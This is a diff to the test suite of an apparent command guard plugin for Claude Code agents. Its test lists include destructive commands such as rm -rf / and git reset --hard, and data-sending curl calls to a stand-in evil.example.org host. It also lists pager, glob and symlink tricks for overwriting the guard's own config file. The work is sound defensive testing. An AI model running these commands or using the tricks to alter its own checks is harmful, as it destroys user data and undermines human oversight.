@@ -44,6 +44,7 @@ const R = {
   envf: repo('envf', 'feature-x'),
   ok: repo('ok', 'feature-x'),
 };
+fs.writeFileSync(path.join(R.dirty, 'b.txt'), 'clean\n'); g(R.dirty, 'add', 'b.txt'); g(R.dirty, 'commit', '-q', '-m', 'b');
 fs.writeFileSync(path.join(R.dirty, 'a.txt'), 'changed\n');
 fs.mkdirSync(path.join(R.sec, 'src'));
 fs.writeFileSync(path.join(R.sec, 'src', 'config.js'), `const a = 1;\nconst key = "${FAKE.aws}";\nconst t = '${FAKE.gh}';\nconst c = "${FAKE.ant}";\nconst password = "${FAKE.generic}";\n`);
@@ -106,6 +107,16 @@ const BLOCK = [
   ['git checkout -f dirty', 'git checkout -f other', 'dirty'],
   ['git restore . dirty', 'git restore .', 'dirty'],
   ['git restore --worktree . dirty', 'git restore --worktree .', 'dirty'],
+  // named dirty paths (dogfood 12 Dec): restore / checkout of one file throws its changes away too
+  ['git restore dirty file', 'git restore a.txt', 'dirty'],
+  ['git restore -- dirty file', 'git restore -- a.txt', 'dirty'],
+  ['git restore --source HEAD dirty file', 'git restore --source HEAD a.txt', 'dirty'],
+  ['git restore -s HEAD dirty file', 'git restore -s HEAD a.txt b.txt', 'dirty'],
+  ['git checkout -- dirty file', 'git checkout -- a.txt', 'dirty'],
+  ['git checkout dirty file', 'git checkout a.txt', 'dirty'],
+  ['git checkout HEAD dirty file', 'git checkout HEAD a.txt', 'dirty'],
+  ['git checkout HEAD -- dirty file', 'git checkout HEAD -- a.txt', 'dirty'],
+  ['git -C dir restore dirty file', `git -C ${R.dirty} restore a.txt`],
   ['rm -rf root', 'rm -rf /'],
   ['rm -rf /*', 'rm -rf /*'],
   ['rm -rf home', 'rm -rf ~'],
@@ -192,7 +203,13 @@ const ALLOW = [
   ['git reset --soft', 'git reset --soft HEAD~1'],
   ['git restore --staged .', 'git restore --staged .', 'dirty'],
   ['git checkout . with clean tree', 'git checkout .'],
-  ['git restore one file', 'git restore a.txt', 'dirty'],
+  ['git restore a clean file in a dirty tree', 'git restore b.txt', 'dirty'],
+  ['git checkout -- a clean file in a dirty tree', 'git checkout -- b.txt', 'dirty'],
+  ['git restore --staged dirty file', 'git restore --staged a.txt', 'dirty'],
+  ['git checkout a branch with a dirty tree', 'git checkout feature-x', 'dirty'],
+  ['git checkout main with a dirty tree', 'git checkout main', 'dirty'],
+  ['git checkout a name that is neither', 'git checkout no-such-thing', 'dirty'],
+  ['git restore one file in a clean tree', 'git restore a.txt'],
   ['git stash', 'git stash'],
   ['git rebase on feature', 'git rebase main'],
   ['grep src', 'grep foo src/'],
@@ -301,6 +318,11 @@ check('scan: clean staged diff does not mention secrets', bash('git commit -m x'
 const outside = path.join(os.homedir(), 'nl-test-project');
 check('rm -rf under /tmp allowed for a project outside /tmp',
   run('bash', { tool_name: 'Bash', tool_input: { command: 'rm -rf ' + path.join(os.tmpdir(), 'sa-scratch-dir') } }, outside, { CLAUDE_PROJECT_DIR: outside }).d === 'allow');
+// nine-lives#5: /tmp stays allowed when $TMPDIR points elsewhere, and $TMPDIR/x is a known path, not a variable
+const TD = path.join(tmp, 'own-tmpdir'); fs.mkdirSync(TD, { recursive: true });
+const rmo = (cmd) => run('bash', { tool_name: 'Bash', tool_input: { command: cmd } }, outside, { CLAUDE_PROJECT_DIR: outside, TMPDIR: TD }).d;
+['rm -rf /tmp/claude-1000/job-x', 'rm -r /tmp/sa-scratch', 'rm -rf $TMPDIR/x', 'rm -rf ${TMPDIR}/x', `rm -rf ${TD}/x`].forEach((cmd) => check(`temp dir delete allowed: ${cmd}`, rmo(cmd) === 'allow', rmo(cmd)));
+['rm -rf /tmp', 'rm -rf $TMPDIR', 'rm -rf $TMPDIRX/a', 'rm -rf /tmp/../etc', 'rm -rf /var/tmpx'].forEach((cmd) => check(`temp dir itself / lookalikes still blocked: ${cmd}`, rmo(cmd) === 'deny', rmo(cmd)));
 
 // Off switches
 check('NINE_LIVES_OFF=force-push allows -f', run('bash', { tool_name: 'Bash', tool_input: { command: 'git push -f origin feature-x' } }, R.feat, { NINE_LIVES_OFF: 'force-push' }).d === 'allow');
@@ -507,6 +529,33 @@ check('edit with other tool shapes asks (path, edits[], upper case)', ['path', '
 BASH_ASK.forEach((cmd) => { const r = cc(cmd); check(`bash config write asks: ${cmd}`, r.d === 'ask' && r.reason.includes('config-edit'), r.d); });
 ['cat .claude/nine-lives.json', 'ls -l .claude/nine-lives.json', 'grep rules .claude/nine-lives.json', 'git status', 'ls .claude', 'cat .claude/nine-lives.json 2>/dev/null',
   'git diff .claude/nine-lives.json', 'git show HEAD:.claude/nine-lives.json', 'git add src/a.js .claude/settings.json'].forEach((cmd) => check(`bash reading config does not ask: ${cmd}`, cc(cmd).d === 'allow', cc(cmd).d));
+// the real false asks from 11-12 Dec (~/.claude/nine-lives.log); all were denied in unattended runs
+const REAL_FALSE = ['gh pr view 10 -R Cikle/nine-lives --json state,mergeCommit -q .state',
+  'gh issue list -R Cikle/nine-lives --state all --json number,title,state',
+  'gh pr view 9 -R Cikle/nine-lives --json state,mergeCommit --jq ".state + \\" \\" + .mergeCommit.oid"', 'gh repo view Cikle/nine-lives --json visibility,description',
+  'sqlite3 -readonly /srv/recon/projects/clove/data/basepump-paper.db "SELECT delay, status, why, exit_sim, count(*), round(avg(net),3) FROM trades GROUP BY 1,2,3,4"',
+  `python3 -I -c "import sqlite3; c=sqlite3.connect('file:/srv/x/bp-copy.db?mode=ro', uri=True); print(c.execute('select status, count(*) from guarded group by 1').fetchall())"`,
+  'git branch --show-current && echo "---CACHED---" && git diff --cached --name-only && echo "---STATUS (head)---" && git status --short | head -20 && grep -n "urlopen\\|def send" w.py 2>/dev/null; echo "---FILES---"; ls x.py 2>&1; find . -name clove-dc.sh -not -path "./.git/*" 2>/dev/null | head -3',
+  'cd /srv/recon/scratch/stackeval; ls cursor/src/pstack cursor/src/pstack/* | head', 'ls src/*.json', 'cat .claude/*.json', 'git --no-pager log -1 -- .claude/nine-lives.json',
+  'git -C /x/nine-lives branch --show-current', 'echo "see nine-lives.json" | head -1'];
+REAL_FALSE.forEach((cmd) => check(`config-edit no longer asks: ${cmd.slice(0, 70)}`, cc(cmd).d === 'allow', cc(cmd).reason.slice(0, 80)));
+// must still ask: #6 gaps now closed, glob tricks that reach a config, and the read-only shapes' limits
+fs.mkdirSync(path.join(R.feat, '.claude'), { recursive: true });
+fs.rmSync(path.join(R.feat, 'cl-link'), { force: true });
+fs.symlinkSync(path.join(R.feat, '.claude'), path.join(R.feat, 'cl-link'));
+const STILL_ASK = ['GIT_PAGER="cp /tmp/x .claude/nine-lives.json" git show', 'git -c core.pager="cp /tmp/x ~/.claude/nine-lives.json" show',
+  'git -c core.pager=x --no-pager log nine-lives.json', 'cp /tmp/x ~/.claude/nine-lives.js[o]n', 'cp /tmp/x ~/.claude/nine-l?ves.js?n',
+  'cd .cl*; cp /tmp/x *', 'cp /tmp/x ~/.c{l,}aude/n*', 'cp /tmp/x .[c]laude/*', 'cd ~/.claude; cp /tmp/x *', 'shopt -s dotglob; cp /tmp/x *',
+  'cp /tmp/x .n*', 'cp /tmp/x cl-link/*', 'D=x; cp /tmp/x $D/*', 'cd sub; cp /tmp/x *', 'cp /tmp/x ./.claude/../.claude/*',
+  'gh pr view 1 -R x/nine-lives --json a --web', 'gh pr view 1 -R x/nine-lives --json a -w', 'gh pr view 1 -R x/nine-lives --json a | sh',
+  'GH_PAGER=x gh pr view 1 -R a/nine-lives --json a', 'gh pr view 1 -R x/nine-lives --json a > .claude/nine-lives.json', 'gh pr checkout 1 -R x/nine-lives --json',
+  'gh api repos/x/nine-lives --json', 'gh pr view 1 -R x/nine-lives --json a', 'cat nine-lives.json x', 'git diff --outp=x nine-lives.json',
+  'git diff --output=.claude/nine-lives.json', 'git --git-dir=x show nine-lives.json', 'git branch -D nine-lives json', 'git branch -m nine-lives json',
+  'echo x | tee nine-lives.json', 'env cat nine-lives.json', 'X=1 cat nine-lives.json'];
+STILL_ASK.forEach((cmd) => { const r = cc(cmd); check(`config-edit still asks: ${cmd}`, r.d === 'ask' && r.reason.includes('config-edit'), r.d); });
+const inDot = run('bash', { tool_name: 'Bash', tool_input: { command: 'cp /tmp/x *' } }, path.join(R.feat, '.claude'), { NINE_LIVES_PRESET: '', NINE_LIVES_OFF: 'all' });
+check('config-edit: bare * asks when the cwd is a .claude folder', inDot.d === 'ask', inDot.d);
+check('config-edit: bare * elsewhere does not ask', cc('cp /tmp/x *').d === 'allow' && cc('cp /tmp/x */*').d === 'allow');
 // known false positive, same as main: a repo path with "nine-lives" plus any "json" asks. Tracked in nine-lives#7.
 check('repo path + json still asks (nine-lives#7)', cc('git -C /x/nine-lives/repo add package.json README.md').d === 'ask');
 clear();
@@ -534,7 +583,11 @@ clear();
 // block message tells Claude to ask the user first
 const bm = c('git reset --hard');
 check('block message asks the user once / project / keep blocking', bm.reason.includes('Allow this once, always for this project, or keep blocking?') && bm.reason.trim().split('\n').pop().startsWith('To change this:'));
-check('ask message says approve the prompt for once', c('git add -A').reason.includes('Approve this prompt to allow it once'));
+check('ask message says approve the prompt for once', c('git add -A').reason.includes('Approve to allow once'));
+// unattended: no Next / To change this lines (nobody can answer or edit the config), one unattended line at the end
+const ub = c('git reset --hard', 'feat', { NINE_LIVES_UNATTENDED: '1' });
+check('unattended block message is short', ub.d === 'deny' && !ub.reason.includes('Next:') && !ub.reason.includes('To change this') && ub.reason.trim().endsWith('report it as blocked.'), ub.reason);
+check('block message stays under 600 characters', bm.reason.length < 600, String(bm.reason.length));
 
 // /nine-lives why
 check('why prints the reason and presets', (() => {
@@ -655,7 +708,8 @@ check('outbound: user outboundHosts allows a host and its subdomains', ob('curl 
 clear(); put(CFG, { outboundHosts: ['evil.example.org'] });
 check('outbound: project file cannot add hosts', (() => { const r = ob('curl -d x https://evil.example.org'); return r.ctx.includes('[outbound]') && r.ctx.includes('read only from ~/.claude'); })());
 clear();
-check('outbound: warns every time, not once per session', ['a', 'b'].every(() => ws('curl -d x https://evil.example.org', 's9').ctx.includes('[outbound]')));
+check('outbound: warns once per host per session', ws('curl -d x https://evil.example.org', 's9').ctx.includes('[outbound]')
+  && !ws('curl -d y https://evil.example.org', 's9').ctx.includes('[outbound]') && ws('curl -d x https://other.example.org', 's9').ctx.includes('[outbound]'));
 
 // ---------- injection detector (PostToolUse) ----------
 const IH = path.join(tmp, 'injhome');
@@ -738,6 +792,24 @@ const big = (NORMAL_BLOG + NORMAL_README).repeat(Math.ceil(200 * 1024 / (NORMAL_
 const ms = Math.min(...[1, 2, 3].map(() => { const t = process.hrtime.bigint(); findInjections(big); return Number(process.hrtime.bigint() - t) / 1e6; }));
 check('injection: the plugin\'s own README, guard and tests trip nothing', ['README.md', 'hooks/guard.js', 'tests/run.js'].every((f) => !findInjections(fs.readFileSync(path.join(__dirname, '..', f), 'utf8')).length));
 check(`injection: 200 KB scanned in ${ms.toFixed(1)} ms (< 20)`, ms < 20);
+
+// doctor / SessionStart: claude sessions older than this guard.js copy (fake ps on PATH)
+const PSD = path.join(tmp, 'fakeps'); fs.mkdirSync(PSD, { recursive: true });
+fs.writeFileSync(path.join(PSD, 'ps'), '#!/bin/sh\ncat "$FAKE_PS_OUT"\n', { mode: 0o755 });
+const psRun = (lines, ...a) => {
+  const f = path.join(PSD, 'out.txt'); fs.writeFileSync(f, lines.join('\n') + '\n');
+  return cp.spawnSync('node', [GUARD, ...a], { input: '{}', encoding: 'utf8', env: { ...env, PATH: PSD + path.delimiter + env.PATH, FAKE_PS_OUT: f } }).stdout;
+};
+const OLD = '  2170 Mon Nov 16 21:23:34 2020 claude'; const NEW = '288625 Sat Dec  5 00:08:24 2099 claude'; const OTHER = '  99 Mon Nov 16 21:23:34 2020 node';
+const dOut = psRun([OLD, NEW, OTHER], 'doctor');
+check('doctor lists the session older than the install, not newer ones or other programs', /1 of 2 claude sessions/.test(dOut) && dOut.includes('pid 2170') && !dOut.includes('288625') && !dOut.includes('pid 99'), dOut);
+check('doctor: all fine says so', /All 1 running claude sessions/.test(psRun([NEW], 'doctor')));
+check('doctor through /nine-lives config doctor', psRun([OLD], 'config', 'doctor').includes('pid 2170'));
+const sOut = psRun([OLD, NEW], 'session');
+check('SessionStart warns the user about older sessions', (() => { try { const o = JSON.parse(sOut); return o.systemMessage.includes('2170') && o.hookSpecificOutput.hookEventName === 'SessionStart'; } catch (e) { return false; } })(), sOut);
+check('SessionStart is silent when every session is newer', psRun([NEW], 'session') === '');
+check('SessionStart is silent without ps', cp.spawnSync(process.execPath, [GUARD, 'session'], { input: '{}', encoding: 'utf8', env: { ...env, PATH: '/nonexistent' } }).stdout === '');
+check('hooks.json runs the SessionStart check', JSON.parse(fs.readFileSync(path.join(__dirname, '..', 'hooks', 'hooks.json'), 'utf8')).hooks.SessionStart[0].hooks[0].command.endsWith('guard.js" session'));
 
 // Fail-open on garbage input
 const bad = cp.spawnSync('node', [GUARD, 'bash'], { input: 'not json', encoding: 'utf8' });
